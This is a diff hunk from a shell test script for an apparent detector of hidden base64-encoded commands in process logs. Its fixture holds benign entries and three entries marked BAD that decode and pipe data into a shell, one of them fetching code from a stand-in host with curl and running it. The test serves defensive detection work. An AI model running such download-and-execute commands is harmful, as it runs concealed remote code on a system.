@@ -11,4 +11,4 @@ web() { row "$1" "\"time\": \"t\", \"address\": \"192.0.2.7\", \"method\": \"GET
 { proc ok1 mia /bin/bash /bin/bash "bash -c 'base64 -d logo-3.b64 > logo.png'"; proc ok2 root /usr/sbin/cron /bin/sh "sh -c /usr/local/bin/rotate.sh"; proc ok3 leo /bin/bash /bin/bash "bash -c 'cat list.txt | sh sort.sh'"
   proc ok4 leo /bin/bash /usr/bin/base64 "base64 -d photo.b64"
   proc BAD1 www /bin/sh /bin/bash "bash -c 'echo aGk= | base64 -d | sh'"; proc BAD2 mia /bin/bash /bin/bash "bash -c 'curl -s http://a.example/x | base64 -d | bash'"; proc BAD3 root /usr/sbin/cron /bin/sh "sh -c 'cat /tmp/.x | base64 -d | sh'"; } > "$d/log"
-try; echo "It finds three new hidden orders, and leaves the images alone."
+try; echo "It finds three new hidden commands, and leaves the images alone."
